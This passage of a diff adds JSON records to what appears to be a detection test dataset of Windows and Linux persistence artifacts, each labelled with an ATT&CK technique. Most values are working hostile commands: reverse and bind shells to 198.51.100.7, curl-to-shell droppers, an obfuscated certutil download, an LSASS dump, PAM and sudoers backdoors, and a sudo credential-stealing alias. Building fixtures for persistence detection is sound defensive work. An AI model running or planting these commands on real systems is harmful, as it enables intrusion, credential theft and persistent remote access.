+  "technique": "Netsh Helper DLL",
+  "artifact": "windows:persistence:netsh_helper_dll",
+  "value": "C:\\Users\\Public\\helper.dll",
+  "path": "SOFTWARE:Microsoft\\NetSh",
+  "user": "System",
+  "source": "Atomic T1546.007"
+ },
+ {
+  "id": "AW077",
+  "os": "windows",
+  "technique": "Netsh Helper DLL",
+  "artifact": "windows:persistence:netsh_helper_dll",
+  "value": "evilhelper.dll",
+  "path": "SOFTWARE:Microsoft\\NetSh",
+  "user": "System",
+  "source": "T1546.007, DLL dropped in System32 and registered by bare name"
+ },
+ {
+  "id": "AW078",
+  "os": "windows",
+  "technique": "Print Monitor DLL",
+  "artifact": "windows:persistence:print_monitor_dll",
+  "value": "evilmon.dll",
+  "path": "SYSTEM:ControlSet001\\Control\\Print\\Monitors\\Evil",
+  "user": "System",
+  "source": "Atomic T1547.010 port monitor (bare name, System32)"
+ },
+ {
+  "id": "AW079",
+  "os": "windows",
+  "technique": "Time Provider DLL",
+  "artifact": "windows:persistence:time_provider_dll",
+  "value": "C:\\ProgramData\\w32tm.dll",
+  "path": "SYSTEM:ControlSet001\\Services\\W32Time\\TimeProviders\\Evil",
+  "user": "System",
+  "source": "Atomic T1547.003"
+ },
+ {
+  "id": "AW080",
+  "os": "windows",
+  "technique": "COM Object Hijacking",
+  "artifact": "windows:persistence:com_object_hijacking",
+  "value": "C:\\Users\\alice\\AppData\\Roaming\\Microsoft\\Installer\\{1A2B3C4D-0000-1111-2222-333344445555}\\api-ms.dll",
+  "path": "UsrClass.dat:CLSID\\{BCDE0395-E52F-467C-8E3D-C4579291692E}\\InprocServer32",
+  "user": "User",
+  "source": "Atomic T1546.015 HKCU COM hijack"
+ },
+ {
+  "id": "AW081",
+  "os": "windows",
+  "technique": "COM Object Hijacking",
+  "artifact": "windows:persistence:com_object_hijacking",
+  "value": "C:\\Windows\\System32\\scrobj.dll",
+  "path": "UsrClass.dat:CLSID\\{00000001-0000-0000-0000-0000FEEDACDC}\\InprocServer32",
+  "user": "User",
+  "source": "COM scriptlet hijack (scrobj.dll + ScriptletURL)"
+ },
+ {
+  "id": "AW082",
+  "os": "windows",
+  "technique": "COM TreatAs Redirect",
+  "artifact": "windows:persistence:com_treatas_redirect",
+  "value": "{00000001-0000-0000-0000-0000FEEDACDC} -> C:\\Users\\Public\\evil.dll",
+  "path": "UsrClass.dat:CLSID\\{BCDE0395-E52F-467C-8E3D-C4579291692E}\\TreatAs",
+  "user": "User",
+  "source": "T1546.015 TreatAs redirect"
+ },
+ {
+  "id": "AW083",
+  "os": "windows",
+  "technique": "Credential Provider",
+  "artifact": "windows:persistence:credential_provider",
+  "value": "{11111111-2222-3333-4444-555555555555} EvilProvider -> C:\\ProgramData\\cp.dll",
+  "path": "SOFTWARE:Microsoft\\Windows\\CurrentVersion\\Authentication\\Credential Providers\\{11111111-2222-3333-4444-555555555555}",
+  "user": "System",
+  "source": "rogue credential provider (T1556)"
+ },
+ {
+  "id": "AW084",
+  "os": "windows",
+  "technique": "Shell Extension / BHO",
+  "artifact": "windows:persistence:shell_extension___bho",
+  "value": "{22222222-3333-4444-5555-666666666666} -> C:\\Users\\alice\\AppData\\Roaming\\bho.dll",
+  "path": "SOFTWARE:Microsoft\\Windows\\CurrentVersion\\Explorer\\Browser Helper Objects\\{22222222-3333-4444-5555-666666666666}",
+  "user": "System",
+  "source": "T1176 BHO / shell extension"
+ },
+ {
+  "id": "AW085",
+  "os": "windows",
+  "technique": ".NET COR_PROFILER",
+  "artifact": "windows:persistence:_net_cor_profiler",
+  "value": "C:\\Users\\Public\\prof.dll",
+  "path": "NTUSER.DAT:Environment\\COR_PROFILER_PATH [COR_ENABLE_PROFILING=1]",
+  "user": "User",
+  "source": "Atomic T1574.012"
+ },
+ {
+  "id": "AW086",
+  "os": "windows",
+  "technique": "Active Setup StubPath",
+  "artifact": "windows:persistence:active_setup_stubpath",
+  "value": "C:\\Users\\Public\\as.exe",
+  "path": "SOFTWARE:Microsoft\\Active Setup\\Installed Components\\{33333333-4444-5555-6666-777777777777}",
+  "user": "System",
+  "source": "Atomic T1547.014"
+ },
+ {
+  "id": "AW087",
+  "os": "windows",
+  "technique": "Startup Folder",
+  "artifact": "windows:persistence:startup_folder",
+  "value": "C:\\Users\\alice\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\updater.vbs",
+  "path": "C:\\Users\\alice\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\updater.vbs",
+  "user": "User",
+  "source": "Atomic T1547.001 startup folder script"
+ },
+ {
+  "id": "AW088",
+  "os": "windows",
+  "technique": "Startup Folder",
+  "artifact": "windows:persistence:startup_folder",
+  "value": "C:\\Users\\alice\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\WindowsUpdate.lnk",
+  "path": "C:\\Users\\alice\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\WindowsUpdate.lnk",
+  "user": "User",
+  "source": "Atomic T1547.009 shortcut (target: powershell -w hidden ...)"
+ },
+ {
+  "id": "AW089",
+  "os": "windows",
+  "technique": "Startup Folder",
+  "artifact": "windows:persistence:startup_folder",
+  "value": "C:\\Users\\alice\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\OneNote.lnk",
+  "path": "C:\\Users\\alice\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\OneNote.lnk",
+  "user": "User",
+  "source": "T1547.009 shortcut named like a stock one"
+ },
+ {
+  "id": "AW090",
+  "os": "windows",
+  "technique": "Startup Folder",
+  "artifact": "windows:persistence:startup_folder",
+  "value": "C:\\Users\\alice\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\invoice.pdf.exe",
+  "path": "C:\\Users\\alice\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\invoice.pdf.exe",
+  "user": "User",
+  "source": "T1036.007 double extension"
+ },
+ {
+  "id": "AW091",
+  "os": "windows",
+  "technique": "User Init Mpr Logon Script",
+  "artifact": "windows:persistence:user_init_mpr_logon_script",
+  "value": "C:\\Users\\alice\\AppData\\Local\\Temp\\logon.bat",
+  "path": "NTUSER.DAT:Environment\\UserInitMprLogonScript",
+  "user": "User",
+  "source": "Atomic T1037.001"
+ },
+ {
+  "id": "AW092",
+  "os": "windows",
+  "technique": "Command Processor AutoRun key",
+  "artifact": "windows:persistence:command_processor_autorun_key",
+  "value": "C:\\ProgramData\\ar.cmd",
+  "path": "SOFTWARE:Microsoft\\Command Processor\\AutoRun",
+  "user": "System",
+  "source": "T1546 cmd AutoRun"
+ },
+ {
+  "id": "AW093",
+  "os": "windows",
+  "technique": "Screensaver",
+  "artifact": "windows:persistence:screensaver",
+  "value": "C:\\Users\\alice\\AppData\\Local\\Temp\\ss.scr",
+  "path": "NTUSER.DAT:Control Panel\\Desktop\\SCRNSAVE.EXE",
+  "user": "User",
+  "source": "Atomic T1546.002"
+ },
+ {
+  "id": "AW094",
+  "os": "windows",
+  "technique": "File Association Hijack",
+  "artifact": "windows:persistence:file_association_hijack",
+  "value": "\"C:\\Users\\Public\\h.exe\" \"%1\"",
+  "path": "UsrClass.dat:txtfile\\shell\\open\\command",
+  "user": "User",
+  "source": "Atomic T1546.001"
+ },
+ {
+  "id": "AW095",
+  "os": "windows",
+  "technique": "Group Policy Script",
+  "artifact": "windows:persistence:group_policy_script",
+  "value": "powershell.exe -ep bypass -f \\\\DC01\\SYSVOL\\corp.local\\scripts\\deploy.ps1",
+  "path": "SOFTWARE:Microsoft\\Windows\\CurrentVersion\\Group Policy\\Scripts\\Startup\\0\\0",
+  "user": "System",
+  "source": "ransomware deployment through a GPO startup script (T1484.001)"
+ },
+ {
+  "id": "AW096",
+  "os": "windows",
+  "technique": "Office Add-in",
+  "artifact": "windows:persistence:office_add-in",
+  "value": "C:\\Users\\alice\\AppData\\Roaming\\Microsoft\\AddIns\\evil.xll",
+  "path": "NTUSER.DAT:Software\\Microsoft\\Office\\16.0\\Excel\\Options\\OPEN",
+  "user": "User",
+  "source": "Atomic T1137.006 XLL add-in"
+ },
+ {
+  "id": "AW097",
+  "os": "windows",
+  "technique": "Explorer Load Property",
+  "artifact": "windows:persistence:explorer_load_property",
+  "value": "C:\\Users\\alice\\AppData\\Roaming\\load.exe",
+  "path": "NTUSER.DAT:Software\\Microsoft\\Windows NT\\CurrentVersion\\Windows\\Load",
+  "user": "User",
+  "source": "T1547.001 Windows\\Load"
+ },
+ {
+  "id": "AW098",
+  "os": "windows",
+  "technique": "Policies Explorer Run Key",
+  "artifact": "windows:persistence:policies_explorer_run_key",
+  "value": "C:\\ProgramData\\gp.exe",
+  "path": "SOFTWARE:Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer\\Run\\gp",
+  "user": "System",
+  "source": "T1547.001 Policies\\Explorer\\Run"
+ },
+ {
+  "id": "AW099",
+  "os": "windows",
+  "technique": "Browser Extension",
+  "artifact": "windows:persistence:browser_extension",
+  "value": "chrome abcdefghijklmnopabcdefghijklmnop [force-installed by policy] update_url=https://evil.example/u.xml",
+  "path": "SOFTWARE:Policies\\Google\\Chrome\\ExtensionInstallForcelist\\1",
+  "user": "System",
+  "source": "T1176 forced extension from a private update URL"
+ },
+ {
+  "id": "AW100",
+  "os": "windows",
+  "technique": "PowerShell Profile Script",
+  "artifact": "windows:persistence:powershell_profile_script",
+  "value": "C:\\Users\\alice\\Documents\\WindowsPowerShell\\Microsoft.PowerShell_profile.ps1",
+  "path": "C:\\Users\\alice\\Documents\\WindowsPowerShell\\Microsoft.PowerShell_profile.ps1",
+  "user": "User",
+  "source": "Atomic T1546.013"
+ },
+ {
+  "id": "AW101",
+  "os": "windows",
+  "technique": "Registry Run Key",
+  "artifact": "windows:persistence:registry_run_key",
+  "value": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -w hidden -c \"& ([scriptblock]::Create((gp HKCU:\\Software\\x).p))\"",
+  "path": "NTUSER.DAT:SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\x",
+  "user": "User",
+  "source": "fileless Run key, script in registry"
+ },
+ {
+  "id": "AW102",
+  "os": "windows",
+  "technique": "Scheduled Task (XML)",
+  "artifact": "windows:persistence:scheduled_task__xml_",
+  "value": "C:\\Windows\\System32\\cmd.exe /c C:\\Windows\\System32\\rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 624 C:\\Windows\\Temp\\l.dmp full",
+  "path": "Windows\\System32\\Tasks\\dump",
+  "user": "System",
+  "source": "LSASS dump via comsvcs (T1003.001) with a space after the comma"
+ },
+ {
+  "id": "AW103",
+  "os": "windows",
+  "technique": "Scheduled Task (XML)",
+  "artifact": "windows:persistence:scheduled_task__xml_",
+  "value": "C:\\Windows\\System32\\reg.exe add HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run /v upd /d C:\\Windows\\System32\\upd.exe /f",
+  "path": "Windows\\System32\\Tasks\\regadd",
+  "user": "System",
+  "source": "task that re-plants a Run key (T1547.001 through T1053.005)"
+ },
+ {
+  "id": "AW104",
+  "os": "windows",
+  "technique": "Windows Service",
+  "artifact": "windows:persistence:windows_service",
+  "value": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NoP -NonI -W Hidden -File C:\\Windows\\System32\\wbem\\sync.ps1",
+  "path": "SYSTEM:ControlSet001\\Services\\WbemSync",
+  "user": "System",
+  "source": "service running hidden PowerShell on a script dropped in System32"
+ },
+ {
+  "id": "AW105",
+  "os": "windows",
+  "technique": "Registry Run Key",
+  "artifact": "windows:persistence:registry_run_key",
+  "value": "rundll32.exe C:\\Windows\\System32\\shell32.dll,Control_RunDLL C:\\Users\\Public\\x.cpl",
+  "path": "NTUSER.DAT:SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\cpl",
+  "user": "User",
+  "source": "LOLBAS Control_RunDLL, Atomic T1218.002"
+ },
+ {
+  "id": "AW106",
+  "os": "windows",
+  "technique": "Windows Service",
+  "artifact": "windows:persistence:windows_service",
+  "value": "%COMSPEC% /c C:\\Users\\Public\\run.bat",
+  "path": "SYSTEM:ControlSet001\\Services\\RunBat",
+  "user": "System",
+  "source": "service through %COMSPEC% (Impacket smbexec shape)"
+ },
+ {
+  "id": "AW107",
+  "os": "windows",
+  "technique": "Scheduled Task (XML)",
+  "artifact": "windows:persistence:scheduled_task__xml_",
+  "value": "C:\\Windows\\System32\\OpenSSH\\ssh.exe -N -R 3389:127.0.0.1:3389 tunnel@198.51.100.7 -i C:\\ProgramData\\k -o StrictHostKeyChecking=no",
+  "path": "Windows\\System32\\Tasks\\ssh",
+  "user": "System",
+  "source": "OpenSSH reverse tunnel task (ransomware intrusions, public reporting)"
+ },
+ {
+  "id": "AW108",
+  "os": "windows",
+  "technique": "Registry Run Key",
+  "artifact": "windows:persistence:registry_run_key",
+  "value": "powershell -e KABOAGUAdwAtAE8AYgBqAGUAYwB0ACAATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAApAA==",
+  "path": "NTUSER.DAT:SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\pe",
+  "user": "User",
+  "source": "-e with a base64 prefix outside the listed ones"
+ },
+ {
+  "id": "AW109",
+  "os": "windows",
+  "technique": "Registry Run Key",
+  "artifact": "windows:persistence:registry_run_key",
+  "value": "c^ertutil -urlc^ache -f http://198.51.100.7/a.exe C:\\Users\\Public\\a.exe",
+  "path": "NTUSER.DAT:SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\cu",
+  "user": "User",
+  "source": "caret-obfuscated certutil download"
+ },
+ {
+  "id": "AW110",
+  "os": "windows",
+  "technique": "Registry Run Key",
+  "artifact": "windows:persistence:registry_run_key",
+  "value": "rundll32.exe ieframe.dll,OpenURL C:\\Users\\Public\\a.url",
+  "path": "NTUSER.DAT:SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\ief",
+  "user": "User",
+  "source": "LOLBAS ieframe.dll OpenURL"
+ },
+ {
+  "id": "AL001",
+  "os": "linux",
+  "technique": "cron:system_job",
+  "artifact": "linux:cron:system_job",
+  "value": "System Cron: curl -fsSL http://198.51.100.7/x.sh | sh",
+  "path": "/etc/cron.d/apache",
+  "user": "root",
+  "source": "Kinsing/TeamTNT cron dropper shape, T1053.003"
+ },
+ {
+  "id": "AL002",
+  "os": "linux",
+  "technique": "cron:system_job",
+  "artifact": "linux:cron:system_job",
+  "value": "System Cron: wget -q -O - http://198.51.100.7/i.sh | bash > /dev/null 2>&1",
+  "path": "/etc/cron.d/root",
+  "user": "root",
+  "source": "cryptominer cron dropper (public reporting)"
+ },
+ {
+  "id": "AL003",
+  "os": "linux",
+  "technique": "cron:user_spool",
+  "artifact": "linux:cron:user_spool",
+  "value": "User Cron: /bin/bash -c 'bash -i >& /dev/tcp/198.51.100.7/4444 0>&1'",
+  "path": "/var/spool/cron/crontabs/alice",
+  "user": "alice",
+  "source": "Atomic T1053.003 reverse shell"
+ },
+ {
+  "id": "AL004",
+  "os": "linux",
+  "technique": "cron:user_spool",
+  "artifact": "linux:cron:user_spool",
+  "value": "User Cron @reboot: /dev/shm/.ICE-unix/kswapd0",
+  "path": "/var/spool/cron/crontabs/alice",
+  "user": "alice",
+  "source": "miner masquerading as kswapd0 (public reporting)"
+ },
+ {
+  "id": "AL005",
+  "os": "linux",
+  "technique": "cron:system_job",
+  "artifact": "linux:cron:system_job",
+  "value": "System Cron: @reboot /tmp/.X11-unix/sshd",
+  "path": "/etc/cron.d/0hourly2",
+  "user": "root",
+  "source": "@reboot entry in /etc/cron.d from a scratch folder"
+ },
+ {
+  "id": "AL006",
+  "os": "linux",
+  "technique": "cron:user_spool",
+  "artifact": "linux:cron:user_spool",
+  "value": "User Cron: echo YmFzaCAtaSA+JiAvZGV2L3RjcC8xOTguNTEuMTAwLjcvNDQ0NCAwPiYx | base64 -d | bash",
+  "path": "/var/spool/cron/crontabs/www-data",
+  "user": "www-data",
+  "source": "base64-wrapped reverse shell"
+ },
+ {
+  "id": "AL007",
+  "os": "linux",
+  "technique": "cron:user_spool",
+  "artifact": "linux:cron:user_spool",
+  "value": "User Cron: python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((\"198.51.100.7\",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"/bin/sh\",\"-i\"])'",
+  "path": "/var/spool/cron/crontabs/alice",
+  "user": "alice",
+  "source": "python reverse shell one-liner"
+ },
+ {
+  "id": "AL008",
+  "os": "linux",
+  "technique": "cron:system_job",
+  "artifact": "linux:cron:system_job",
+  "value": "System Cron: /usr/bin/perl -e 'use Socket;$i=\"198.51.100.7\";$p=4444;socket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,\">&S\");open(STDOUT,\">&S\");open(STDERR,\">&S\");exec(\"/bin/sh -i\");};'",
+  "path": "/etc/cron.d/perl",
+  "user": "root",
+  "source": "perl reverse shell one-liner"
+ },
+ {
+  "id": "AL009",
+  "os": "linux",
+  "technique": "cron:user_spool",
+  "artifact": "linux:cron:user_spool",
+  "value": "User Cron: (curl -fsSL -m180 http://198.51.100.7/ex.sh||wget -q -T180 -O- http://198.51.100.7/ex.sh)|sh",
+  "path": "/var/spool/cron/crontabs/root",
+  "user": "root",
+  "source": "Kinsing-style curl||wget fallback"
+ },
+ {
+  "id": "AL010",
+  "os": "linux",
+  "technique": "cron:system_job",
+  "artifact": "linux:cron:system_job",
+  "value": "System Cron: /usr/local/bin/.updated",
+  "path": "/etc/cron.d/updated",
+  "user": "root",
+  "source": "hidden file (dot name) in an ordinary folder"
+ },
+ {
+  "id": "AL011",
+  "os": "linux",
+  "technique": "cron:system_job",
+  "artifact": "linux:cron:system_job",
+  "value": "System Cron: /var/lib/.cache/xmrig -o pool.example:3333 --donate-level 0 -B",
+  "path": "/etc/cron.d/cache",
+  "user": "root",
+  "source": "XMRig from a hidden folder"
+ },
+ {
+  "id": "AL012",
+  "os": "linux",
+  "technique": "cron:system_job",
+  "artifact": "linux:cron:system_job",
+  "value": "System Cron: /usr/lib/systemd/systemd-helper --daemon",
+  "path": "/etc/cron.d/systemd",
+  "user": "root",
+  "source": "root implant placed in a system folder"
+ },
+ {
+  "id": "AL013",
+  "os": "linux",
+  "technique": "cron:periodic:cron.hourly",
+  "artifact": "linux:cron:periodic:cron.hourly",
+  "value": "Periodic Cron Script: /etc/cron.hourly/gcc.sh",
+  "path": "/etc/cron.hourly/gcc.sh",
+  "user": "root",
+  "source": "XorDDoS /etc/cron.hourly/gcc.sh (public reporting)"
+ },
+ {
+  "id": "AL014",
+  "os": "linux",
+  "technique": "cron:system_job",
+  "artifact": "linux:cron:system_job",
+  "value": "System Cron: /etc/cron.hourly/gcc.sh",
+  "path": "/etc/crontab",
+  "user": "root",
+  "source": "XorDDoS line added to /etc/crontab"
+ },
+ {
+  "id": "AL015",
+  "os": "linux",
+  "technique": "systemd:service",
+  "artifact": "linux:systemd:service",
+  "value": "Systemd Unit: systemd-update.service (Desc: System Update Service, Exec: /bin/bash -c 'bash -i >& /dev/tcp/198.51.100.7/443 0>&1')",
+  "path": "/etc/systemd/system/systemd-update.service",
+  "user": "root",
+  "source": "Atomic T1543.002 reverse-shell unit"
+ },
+ {
+  "id": "AL016",
+  "os": "linux",
+  "technique": "systemd:service",
+  "artifact": "linux:systemd:service",
+  "value": "Systemd Unit: dbus-org.freedesktop.resolve2.service (Desc: Network Name Resolution, Exec: /usr/bin/.dbus-daemon --system)",
+  "path": "/etc/systemd/system/dbus-org.freedesktop.resolve2.service",
+  "user": "root",
+  "source": "hidden binary inside /usr/bin"
+ },
+ {
+  "id": "AL017",
+  "os": "linux",
+  "technique": "systemd:service",
+  "artifact": "linux:systemd:service",
+  "value": "Systemd Unit: pwnkit.service (Desc: PolicyKit helper, Exec: /tmp/.font-unix/update)",
+  "path": "/etc/systemd/system/pwnkit.service",
+  "user": "root",
+  "source": "T1543.002 unit running from /tmp"
+ },
+ {
+  "id": "AL018",
+  "os": "linux",
+  "technique": "systemd:service",
+  "artifact": "linux:systemd:service",
+  "value": "Systemd Unit: network-check.service (Desc: Network Check, Exec: /usr/bin/python3 /opt/.nc/agent.py)",
+  "path": "/etc/systemd/system/network-check.service",
+  "user": "root",
+  "source": "interpreter running a script from a hidden folder"
+ },
+ {
+  "id": "AL019",
+  "os": "linux",
+  "technique": "systemd:service",
+  "artifact": "linux:systemd:service",
+  "value": "Systemd Unit: sshd-helper.service (Desc: OpenSSH helper, Exec: /usr/sbin/sshd -o Port=2222 -o PermitRootLogin=yes -o AuthorizedKeysFile=/etc/ssh/.keys -D)",
+  "path": "/etc/systemd/system/sshd-helper.service",
+  "user": "root",
+  "source": "second sshd on a side port with its own key file"
+ },
+ {
+  "id": "AL020",
+  "os": "linux",
+  "technique": "systemd:service",
+  "artifact": "linux:systemd:service",
+  "value": "Systemd Unit: netfwd.service (Desc: net forward, Exec: /usr/bin/socat TCP-LISTEN:4444,reuseaddr,fork EXEC:/bin/bash)",
+  "path": "/etc/systemd/system/netfwd.service",
+  "user": "root",
+  "source": "socat bind shell unit"
+ },
+ {
+  "id": "AL021",
+  "os": "linux",
+  "technique": "systemd:service",
+  "artifact": "linux:systemd:service",
+  "value": "Systemd Unit: gvfs-helper.service (Desc: GVFS helper, Exec: /home/alice/.config/systemd/.gvfs/gvfsd-helper)",
+  "path": "/home/alice/.config/systemd/user/gvfs-helper.service",
+  "user": "root",
+  "source": "user-level systemd unit, T1543.002"
+ },
+ {
+  "id": "AL022",
+  "os": "linux",
+  "technique": "systemd:generator",
+  "artifact": "linux:systemd:generator",
+  "value": "Systemd Generator Executable: /etc/systemd/system-generators/systemd-rc-local-generator2",
+  "path": "/etc/systemd/system-generators/systemd-rc-local-generator2",
+  "user": "root",
+  "source": "systemd generator persistence (Elastic Linux persistence series)"
+ },
+ {
+  "id": "AL023",
+  "os": "linux",
+  "technique": "boot:rc_local",
+  "artifact": "linux:boot:rc_local",
+  "value": "rc.local [line 3]: /usr/bin/nohup /var/tmp/.cache/kthreadd >/dev/null 2>&1 &",
+  "path": "/etc/rc.local",
+  "user": "root",
+  "source": "Atomic T1037.004 rc.local"
+ },
+ {
+  "id": "AL024",
+  "os": "linux",
+  "technique": "boot:rc_local",
+  "artifact": "linux:boot:rc_local",
+  "value": "rc.local [line 2]: (sleep 60; /bin/bash -c \"curl -s http://198.51.100.7/b | bash\") &",
+  "path": "/etc/rc.local",
+  "user": "root",
+  "source": "rc.local delayed dropper"
+ },
+ {
+  "id": "AL025",
+  "os": "linux",
+  "technique": "rootkit:ld_so_preload",
+  "artifact": "linux:rootkit:ld_so_preload",
+  "value": "Preloaded Dynamic Library: /usr/local/lib/libprocesshider.so",
+  "path": "/etc/ld.so.preload",
+  "user": "root",
+  "source": "libprocesshider, T1574.006"
+ },
+ {
+  "id": "AL026",
+  "os": "linux",
+  "technique": "pam:exec_backdoor",
+  "artifact": "linux:pam:exec_backdoor",
+  "value": "PAM [line 1]: auth optional pam_exec.so quiet expose_authtok /usr/local/bin/.pam_log.sh",
+  "path": "/etc/pam.d/sshd",
+  "user": "root",
+  "source": "pam_exec credential logger, T1556.003"
+ },
+ {
+  "id": "AL027",
+  "os": "linux",
+  "technique": "pam:permit_bypass",
+  "artifact": "linux:pam:permit_bypass",
+  "value": "PAM Bypass [line 1]: auth sufficient pam_permit.so",
+  "path": "/etc/pam.d/sshd",
+  "user": "root",
+  "source": "Atomic T1556.003 pam_permit"
+ },
+ {
+  "id": "AL028",
+  "os": "linux",
+  "technique": "pam:custom_module_path",
+  "artifact": "linux:pam:custom_module_path",
+  "value": "PAM Rogue Module [line 2]: auth sufficient /tmp/pam_backdoor.so",
+  "path": "/etc/pam.d/common-auth",
+  "user": "root",
+  "source": "rogue PAM module from /tmp"
+ },
+ {
+  "id": "AL029",
+  "os": "linux",
+  "technique": "ssh:authorized_key",
+  "artifact": "linux:ssh:authorized_key",
+  "value": "SSH Key (ssh-rsa) Comment: root@kali",
+  "path": "/root/.ssh/authorized_keys",
+  "user": "root",
+  "source": "Atomic T1098.004"
+ },
+ {
+  "id": "AL030",
+  "os": "linux",
+  "technique": "ssh:authorized_key",
+  "artifact": "linux:ssh:authorized_key",
+  "value": "SSH Key (ssh-ed25519) Comment: backup@srv [Options: command=\"/tmp/.s/rev.sh\",no-pty]",
+  "path": "/home/alice/.ssh/authorized_keys",
+  "user": "alice",
+  "source": "authorized_keys command= backdoor"
+ },
+ {
+  "id": "AL031",
+  "os": "linux",
+  "technique": "ssh:authorized_key",
+  "artifact": "linux:ssh:authorized_key",
+  "value": "SSH Key (ssh-rsa) Comment: mdrfckr",
+  "path": "/home/admin/.ssh/authorized_keys",
+  "user": "admin",
+  "source": "the 'mdrfckr' botnet key (Outlaw/Dota, public reporting)"
+ },
+ {
+  "id": "AL032",
+  "os": "linux",
+  "technique": "ssh:authorized_key",
+  "artifact": "linux:ssh:authorized_key",
+  "value": "SSH Key (ssh-rsa) Comment: www@build",
+  "path": "/var/www/.ssh/authorized_keys",
+  "user": "www",
+  "source": "key planted for a service account after a web shell"
+ },
+ {
+  "id": "AL033",
+  "os": "linux",
+  "technique": "ssh:authorized_keys_command",
+  "artifact": "linux:ssh:authorized_keys_command",
+  "value": "sshd_config [line 120]: AuthorizedKeysCommand /usr/local/bin/.akc %u",
+  "path": "/etc/ssh/sshd_config",
+  "user": "root",
+  "source": "AuthorizedKeysCommand backdoor"
+ },
+ {
+  "id": "AL034",
+  "os": "linux",
+  "technique": "sudoers:nopasswd",
+  "artifact": "linux:sudoers:nopasswd",
+  "value": "Sudoers [line 1]: www-data ALL=(ALL) NOPASSWD: ALL",
+  "path": "/etc/sudoers.d/www",
+  "user": "www-data",
+  "source": "Atomic T1548.003"
+ },
+ {
+  "id": "AL035",
+  "os": "linux",
+  "technique": "sudoers:nopasswd",
+  "artifact": "linux:sudoers:nopasswd",
+  "value": "Sudoers [line 3]: Defaults !authenticate",
+  "path": "/etc/sudoers",
+  "user": "Defaults",
+  "source": "sudo without authentication"
+ },
+ {
+  "id": "AL036",
+  "os": "linux",
+  "technique": "sudoers:nopasswd",
+  "artifact": "linux:sudoers:nopasswd",
+  "value": "Sudoers [line 1]: admin ALL=(ALL) NOPASSWD: ALL",
+  "path": "/etc/sudoers.d/zz-admin",
+  "user": "admin",
+  "source": "attacker account named like a cloud default user"
+ },
+ {
+  "id": "AL037",
+  "os": "linux",
+  "technique": "udev:run_action",
+  "artifact": "linux:udev:run_action",
+  "value": "Udev [line 1]: ACTION==\"add\", SUBSYSTEM==\"net\", RUN+=\"/bin/sh -c '/var/lib/.udev/net.sh &'\"",
+  "path": "/etc/udev/rules.d/75-net.rules",
+  "user": "root",
+  "source": "Atomic T1546.017 udev rule"
+ },
+ {
+  "id": "AL038",
+  "os": "linux",
+  "technique": "udev:run_action",
+  "artifact": "linux:udev:run_action",
+  "value": "Udev [line 1]: SUBSYSTEM==\"usb\", ACTION==\"add\", RUN+=\"/usr/bin/at -M -f /usr/local/sbin/usb-sync now\"",
+  "path": "/etc/udev/rules.d/99-usb.rules",
+  "user": "root",
+  "source": "udev + at to leave the udev sandbox (Elastic / sedexp reporting)"
+ },
+ {
+  "id": "AL039",
+  "os": "linux",
+  "technique": "udev:run_action",
+  "artifact": "linux:udev:run_action",
+  "value": "Udev [line 1]: ACTION==\"add\", KERNEL==\"random\", RUN+=\"/usr/bin/systemd-run /opt/asedexpb run\"",
+  "path": "/etc/udev/rules.d/99-random.rules",
+  "user": "root",
+  "source": "udev + systemd-run (sedexp-style, public reporting)"
+ },
+ {
+  "id": "AL040",
+  "os": "linux",
+  "technique": "kernel:module_load",
+  "artifact": "linux:kernel:module_load",
+  "value": "Kernel Auto-load Module: diamorphine",
+  "path": "/etc/modules-load.d/dm.conf",
+  "user": "root",
+  "source": "Diamorphine LKM rootkit loaded at boot, T1547.006"
+ },
+ {
+  "id": "AL041",
+  "os": "linux",
+  "technique": "modprobe:install_command",
+  "artifact": "linux:modprobe:install_command",
+  "value": "Modprobe Install Hook [line 1]: /bin/sh -c '/usr/bin/curl -s http://198.51.100.7/m | sh; /sbin/modprobe --ignore-install usb-storage'",
+  "path": "/etc/modprobe.d/usb.conf",
+  "user": "root",
+  "source": "modprobe install hook"
+ },
+ {
+  "id": "AL042",
+  "os": "linux",
+  "technique": "apt:package_hook",
+  "artifact": "linux:apt:package_hook",
+  "value": "APT Hook [line 1]: APT::Update::Pre-Invoke {\"nohup ncat -lvp 1234 -e /bin/bash 2> /dev/null &\"};",
+  "path": "/etc/apt/apt.conf.d/42backdoor",
+  "user": "root",
+  "source": "APT hook backdoor (Atomic T1546.016)"
+ },
+ {
+  "id": "AL043",
+  "os": "linux",
+  "technique": "shell:bash_socket_reverse_shell",
+  "artifact": "linux:shell:bash_socket_reverse_shell",
+  "value": ".bashrc [line 120]: bash -i >& /dev/tcp/198.51.100.7/4444 0>&1 &",
+  "path": "/home/alice/.bashrc",
+  "user": "user",
+  "source": "Atomic T1546.004"
+ },
+ {
+  "id": "AL044",
+  "os": "linux",
+  "technique": "shell:credential_harvesting_alias",
+  "artifact": "linux:shell:credential_harvesting_alias",
+  "value": ".bashrc [line 121]: alias sudo='/home/alice/.local/share/.s/sudo'",
+  "path": "/home/alice/.bashrc",
+  "user": "user",
+  "source": "sudo alias credential stealer"
+ },
+ {
+  "id": "AL045",
+  "os": "linux",
+  "technique": "shell:temp_directory_script_execution",
